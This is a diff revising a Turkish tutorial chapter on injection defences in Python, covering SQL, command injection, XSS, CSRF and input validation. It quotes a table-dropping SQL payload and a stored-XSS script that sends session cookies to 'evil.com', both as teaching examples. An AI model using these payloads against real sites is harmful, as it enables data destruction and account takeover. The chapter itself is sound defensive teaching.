@@ -20,11 +20,11 @@ Bir sabah, sitenin veritabanı boş. Loglarda tek satır var: `admin@app.com'; D
 
 **Hızlı ipucu:** Kod tabanında `grep -ri "SELECT.*+\|INSERT.*+\|os.system\|eval(" .` çalıştır. Çıkan her satır, olası bir enjeksiyon noktasıdır.
 
-OWASP (Açık Web Uygulamaları Güvenlik Projesi, İng. Open Web Application Security Project) Top 10'un üçüncü maddesi enjeksiyondur. Bu bölümde en yaygın dört enjeksiyon türünü Python kod örnekleriyle inceliyoruz: SQL enjeksiyonu (SQL injection), komut enjeksiyonu (command injection), XSS (siteler arası betik çalıştırma, İng. Cross-Site Scripting) ve CSRF (siteler arası istek sahteciliği, İng. Cross-Site Request Forgery).
+OWASP (Açık Dünya Geneli Uygulama Güvenliği Projesi, İng. Open Worldwide Application Security Project) Top 10'un 2025 sürümünde enjeksiyon beşinci maddedir (A05:2025). Bu bölümde üç yaygın enjeksiyon türünü ve onlarla birlikte ele alınması gereken CSRF'yi Python kod örnekleriyle inceliyoruz (CSRF, 2025 listesinde A01 Broken Access Control altındadır): SQL enjeksiyonu (SQL injection), komut enjeksiyonu (command injection), XSS (siteler arası betik çalıştırma, İng. Cross-Site Scripting) ve CSRF (siteler arası istek sahteciliği, İng. Cross-Site Request Forgery).
 
 ## <span class="heading-num">56.1</span> SQL Injection
 
-SQL injection, saldırganın veritabanına SQL kodu enjekte etmesidir. Web tarihindeki en yıkıcı açıklardan biridir. Hala OWASP Top 10'dadır ve hala binlerce sitede bulunur.
+SQL injection, saldırganın veritabanına SQL kodu enjekte etmesidir. Web tarihindeki en yıkıcı açıklardan biridir. Hâlâ OWASP Top 10'dadır ve hâlâ binlerce sitede bulunur.
 
 ### Kötü Kod (Kırılgan)
 
@@ -60,7 +60,7 @@ Daha kötüsü:
 admin@app.com'; DROP TABLE users; --
 ```
 
-Bu, users tablosunu siler (MySQL ve PostgreSQL'de çoklu sorgu desteğiyle; SQLite tek sorgu sınırı nedeniyle engelleyebilir ama koruma amaçlı yazılmış veritabanı sürücüleri her zaman güvenli değildir).
+Bu, users tablosunu siler (sürücü tek çağrıda birden fazla sorguya izin veriyorsa). Python'un `sqlite3` modülünde `execute()` tek sorgu çalıştırır, bu yüzden bu örnek orada hata verir. Buna güvenme: ilk saldırı yine de çalışır.
 
 ### Doğru Kod (Güvenli)
 
@@ -101,7 +101,7 @@ def get_user(email, conn):
 ```
 
 <Accordion question="ORM kullanırsam SQL injection korunur mu?" id="orm-sql">
-Hayır, otomatik olarak değil. Django ORM, SQLAlchemy gibi ORM'ler parameterized query kullanır ve çoğu durumda korur. AMA raw SQL yazdığında (Django'da `raw()`, SQLAlchemy'de `text()`) yine string birleştirme yaparsan injection açığı oluşur. ORM kullanmak güvenlik garantisidir ama raw SQL'de aynı kurallar geçerlidir.
+Hayır, otomatik olarak değil. Django ORM, SQLAlchemy gibi ORM'ler parameterized query kullanır ve çoğu durumda korur. AMA raw SQL yazdığında (Django'da `raw()`, SQLAlchemy'de `text()`) yine string birleştirme yaparsan injection açığı oluşur. ORM iyi bir varsayılandır ama garanti değildir; raw SQL'de aynı kurallar geçerlidir.
 </Accordion>
 
 ## <span class="heading-num">56.2</span> Command Injection
@@ -143,15 +143,17 @@ def ping_host(host):
     # GUVENLI: subprocess.run kullan + shell=False
     # Argumanlari liste olarak ver, string olarak degil
     # shell=False sayesinde metin komut olarak yorumlanmaz
+    # validate_host asagida: tire ile baslayan girdiyi de reddeder
     subprocess.run(
-        ["ping", "-c", "1", host],
+        ["ping", "-c", "1", validate_host(host)],
+        shell=False,
         capture_output=True,
         text=True,
         timeout=5
     )
 ```
 
-`shell=False` ile her arguman ayrı bir liste elemanı olarak işletim sistemine iletilir. `host` değişkeni ne içerirse içersin, tek bir argüman olarak kabul edilir, komut olarak yorumlanmaz.
+`shell=False` ile her arguman ayrı bir liste elemanı olarak işletim sistemine iletilir. `host` değişkeni ne içerirse içersin, tek bir argüman olarak kabul edilir, ayrı bir komut olarak çalışmaz. Ama bu tek başına yetmez: `-f` gibi tireyle başlayan bir değer, `ping` için bir seçenektir (argüman enjeksiyonu). Bu yüzden girdiyi de doğrula.
 
 <Alert level="warning">
 `os.system()` fonksiyonu Python'da güvenli kullanımın neredeyse imkansız olduğu bir fonksiyondur. Modern Python kodunda `os.system()` gördüğünde, bu bir güvenlik kokusudur (code smell). Yerine her zaman `subprocess.run(shell=False)` kullan.
@@ -163,9 +165,10 @@ def ping_host(host):
 import re
 
 def validate_host(host):
-    # Sadece harf, rakam, nokta ve tire icerebilir
-    # ; | & $ ( ) gibi karakterler reddedilir
-    if not re.match(r'^[a-zA-Z0-9.-]+$', host):
+    # Harf veya rakamla baslar; sonra harf, rakam, nokta ve tire gelebilir
+    # ; | & $ ( ) gibi karakterler ve "-f" gibi secenekler reddedilir
+    # fullmatch kullan: re.match + $ sondaki satir sonunu kabul eder
+    if not re.fullmatch(r'[a-zA-Z0-9][a-zA-Z0-9.-]{0,252}', host):
         raise ValueError("Gecersiz host adresi")
     return host
 
@@ -259,14 +262,14 @@ element.innerHTML = DOMPurify.sanitize(userInput)
 ```
 
 <DoDont items={[
-  { text: 'Parameterized query kullan, string birleştirme', type: 'do' },
+  { text: 'Parameterized query kullan', type: 'do' },
   { text: 'subprocess.run(shell=False) kullan', type: 'do' },
-  { text: 'Template engine otomatik escaping güven', type: 'do' },
+  { text: "Template engine'in otomatik escaping'ini açık tut", type: 'do' },
   { text: 'Input validation whitelist ile yap', type: 'do' },
-  { text: 'innerHTML ile kullanıcının verisini yaz', type: 'dont' },
-  { text: 'os.system() veya shell=True kullan', type: 'dont' },
-  { text: 'f-string ile SQL sorgusu oluştur', type: 'dont' },
-  { text: 'eval() veya exec() ile kullanıcı verisi çalıştır', type: 'dont' },
+  { text: 'innerHTML ile kullanıcının verisini yazma', type: 'dont' },
+  { text: 'os.system() veya shell=True kullanma', type: 'dont' },
+  { text: 'f-string ile SQL sorgusu oluşturma', type: 'dont' },
+  { text: 'eval() veya exec() ile kullanıcı verisi çalıştırma', type: 'dont' },
 ]} />
 
 ## <span class="heading-num">56.4</span> CSRF (Cross-Site Request Forgery)
@@ -291,20 +294,29 @@ Tarayıcı bankanın cookie'sini otomatik ekler. Banka "kullanıcı kendi istedi
 
 ```python
 # Flask ornegi - CSRF korumasi
-from flask import Flask, session, request
+from flask import Flask, session, request, render_template
 import os
 import hmac
+import secrets
 
 app = Flask(__name__)
 app.secret_key = os.environ['FLASK_SECRET_KEY']  # Kodda DEGIL, environment variable'da
 
+@app.route('/transfer', methods=['GET'])
+def transfer_form():
+    # Token'i oturum basina bir kez uret, forma gom
+    if 'csrf_token' not in session:
+        session['csrf_token'] = secrets.token_urlsafe(32)
+    return render_template('transfer.html', csrf_token=session['csrf_token'])
+
 @app.route('/transfer', methods=['POST'])
 def transfer():
     # 1. CSRF token kontrol et (sabit sureli karsilastirma - timing attack onlemi)
-    token = session.get('csrf_token', '')
+    token = session.get('csrf_token')
     form_token = request.form.get('csrf_token', '')
-    
-    if not hmac.compare_digest(token, form_token):
+
+    # Oturumda token yoksa REDDET: iki bos degerin karsilastirmasi True doner
+    if not token or not hmac.compare_digest(token.encode(), form_token.encode()):
         return "CSRF token gecersiz", 403
     
     # 2. Islemi gerceklestir
@@ -316,7 +328,7 @@ Forma CSRF token eklenir:
 
 ```html
 <form action="/transfer" method="POST">
-    <!-- Her form gonderiminde benzersiz token -->
+    <!-- Her oturum icin benzersiz, rastgele token -->
     <!-- Saldirgan bu token'i bilemez -->
     <input type="hidden" name="csrf_token" value="{{ csrf_token }}">
     <input name="to" placeholder="Alıcı hesap">
@@ -340,7 +352,7 @@ response.set_cookie(
 ```
 
 <Alert level="tip">
-Django ve Flask-WTF, CSRF korumasını varsayılan olarak açık getirir. Çerçevenin kendi CSRF korumasını kullan, kendi çözümünü yazma. Önemli olan: framework'ün CSRF korumasını kapatmamak.
+Django, CSRF korumasını yeni projelerde açık getirir. Flask'ta Flask-WTF kur ve `CSRFProtect(app)` ile tüm uygulamada aç. Çerçevenin kendi CSRF korumasını kullan, kendi çözümünü yazma. Önemli olan: framework'ün CSRF korumasını kapatmamak.
 </Alert>
 
 ## <span class="heading-num">56.5</span> Input Validation ve Output Encoding
@@ -357,8 +369,8 @@ from datetime import datetime
 
 def validate_email(email):
     """Email formatini dogrula"""
-    pattern = r'^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$'
-    if not re.match(pattern, email):
+    pattern = r'[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}'
+    if not re.fullmatch(pattern, email):
         raise ValueError("Gecersiz email formati")
     return email
 
@@ -381,7 +393,7 @@ def validate_date(date_str):
         raise ValueError("Tarih YYYY-MM-DD formatinda olmali")
 ```
 
-**Kural: Beyaz liste (whitelist) yaklaşımı.** Hangi karakterlerin izinli olduğunu tanımla, diğerlerini reddet. "Hangi karakterleri yasaklayayım?" yaklaşımı (kara liste, blacklist) her zaman delik kalır. Çünkü saldırganın aklına gelmeyen bir karakter bulur.
+**Kural: Beyaz liste (whitelist) yaklaşımı.** Hangi karakterlerin izinli olduğunu tanımla, diğerlerini reddet. "Hangi karakterleri yasaklayayım?" yaklaşımı (kara liste, blacklist) her zaman delik bırakır. Çünkü saldırgan, senin aklına gelmeyen bir karakter bulur.
 
 ### Output Encoding (Çıkış Kodlaması)
 
@@ -395,10 +407,14 @@ import json
 def render_in_html(user_input):
     return html.escape(user_input)
 
-# JavaScript icine gomerken: JSON encode
+# <script> icine gomerken: JSON encode + < > & kacisi
 def render_in_js(user_input):
-    # JSON encode, JavaScript icin guvenli string uretir
-    return json.dumps(user_input)
+    # json.dumps tek basina YETMEZ: "</script>" metnini oldugu gibi birakir
+    # Jinja2 kullaniyorsan bunun yerine {{ deger|tojson }} yaz
+    return (json.dumps(user_input)
+            .replace('<', '\\u003c')
+            .replace('>', '\\u003e')
+            .replace('&', '\\u0026'))
 
 # URL'e yazarken: URL encode
 from urllib.parse import quote
@@ -407,7 +423,7 @@ def render_in_url(user_input):
 ```
 
 <Alert level="info">
-Hangi encode'un kullanılacağı, verinin nereye gideceğine bağlıdır. HTML sayfasına giden veri HTML encode, JavaScript değişkenine giden veri JSON encode, URL parametresine giden veri URL encode edilir. Yanlış encode, yanlış koruma demektir.
+Hangi encode'un kullanılacağı, verinin nereye gideceğine bağlıdır. HTML sayfasına giden veri HTML encode, sayfadaki `<script>` içine giden veri JSON encode ve `<`, `>`, `&` kaçışı (Jinja2'de `|tojson`), URL parametresine giden veri URL encode edilir. Yanlış encode, yanlış koruma demektir.
 </Alert>
 
 <Accordion question="eval() ve exec() neden tehlikeli?" id="eval-danger">
@@ -419,12 +435,12 @@ ORM (Django ORM, SQLAlchemy) parameterized query kullandığı için çoğu duru
 </Accordion>
 
 <Scenario label="Senaryo: Stored XSS ile Oturum Çalma">
-Bir e-ticaret sitesinde ürün yorumları var. Kullanıcılar yorum yazabiliyor. Saldırgan, yorum alanına şunu yazıyor: `<script>fetch('https://evil.com/steal?cookie='+document.cookie)</script>`. Site bu yorumu encode etmeden veritabanına kaydediyor ve diğer kullanıcılara gösteriyor. Her yorumu gören kullanıcının tarayıcısı bu JavaScript'i çalıştırıyor. Session cookie saldırganın sunucusuna gönderiliyor. Saldırgan bu cookie ile kullanıcının hesabına giriş yapıyor. Çözüm: template engine'in otomatik escaping'i açık olmalıydı. Ya da yorum render edilirken `html.escape()` uygulanmalıydı. Stored XSS, tek bir enjeksiyonla binlerce kullanıcıyı etkileyen en tehlikeli XSS türüdür.
+Bir e-ticaret sitesinde ürün yorumları var. Kullanıcılar yorum yazabiliyor. Saldırgan, yorum alanına şunu yazıyor: `<script>fetch('https://evil.com/steal?cookie='+document.cookie)</script>`. Site bu yorumu encode etmeden veritabanına kaydediyor ve diğer kullanıcılara gösteriyor. Her yorumu gören kullanıcının tarayıcısı bu JavaScript'i çalıştırıyor. Session cookie'de `HttpOnly` bayrağı da olmadığı için cookie saldırganın sunucusuna gidiyor. Saldırgan bu cookie ile kullanıcının hesabına giriş yapıyor. Çözüm: template engine'in otomatik escaping'i açık olmalıydı. Ya da yorum render edilirken `html.escape()` uygulanmalıydı. Stored XSS, tek bir enjeksiyonla binlerce kullanıcıyı etkileyen en tehlikeli XSS türüdür.
 </Scenario>
 
 <Checklist title="Enjeksiyon Savunma Kontrol Listesi">
 <li>SQL sorgularında string birleştirme yok, parametreli sorgu (parameterized query) var</li>
-<li>os.system() yok, subprocess.run(shell=False) var</li>
+<li>os.system() yok, subprocess.run(shell=False) ve girdi doğrulama var</li>
 <li>Template engine otomatik escaping açık</li>
 <li>JavaScript tarafında innerHTML yok, textContent var</li>
 <li>Her formda CSRF token var</li>
@@ -434,7 +450,7 @@ Bir e-ticaret sitesinde ürün yorumları var. Kullanıcılar yorum yazabiliyor.
 <li>Çıktı kodlama (output encoding) hedef bağlama göre doğru yapılıyor</li>
 </Checklist>
 
-**Gerçek olay:** 2012'de LinkedIn, 6.5 milyon kullanıcının parolasını sızdırdı. Parolalar SHA-1 ile hash (özet)'lenmişti ama tuzsuz (unsalted). Saldırganlar, hazır rainbow table'larla dakikalar içinde milyonlarca parolayı kırdı. 2016'da sızıntının aslında 165 milyon parolayı kapsadığı ortaya çıktı. Ders: tek başına hash yetmez; tuz (salt) ve yavaş algoritma (bcrypt, Argon2) şarttır.
+**Gerçek olay:** 2012'de LinkedIn, 6.5 milyon kullanıcının parolasını sızdırdı. Parolalar SHA-1 ile hash (özet)'lenmişti ama tuzsuz (unsalted). Saldırganlar, hazır rainbow table'larla dakikalar içinde milyonlarca parolayı kırdı. 2016'da sızıntının aslında 160 milyondan fazla hesabı kapsadığı ortaya çıktı. Ders: tek başına hash yetmez; tuz (salt) ve yavaş algoritma (bcrypt, Argon2) şarttır.
 
 **Benzetme:** Enjeksiyon, bir garsona sipariş verirken "ayrıca kasaya gidip bana 1000 TL ver" cümlesini siparişin içine gizlemektir. Garson iki talimatı tek bir sipariş sanar ve ikisini de uygular. Parametreli sorgu, garsona "bu kelimeler sipariş değil, sadece not" diye ayrı bir kağıda yazmayı öğretmektir.
 
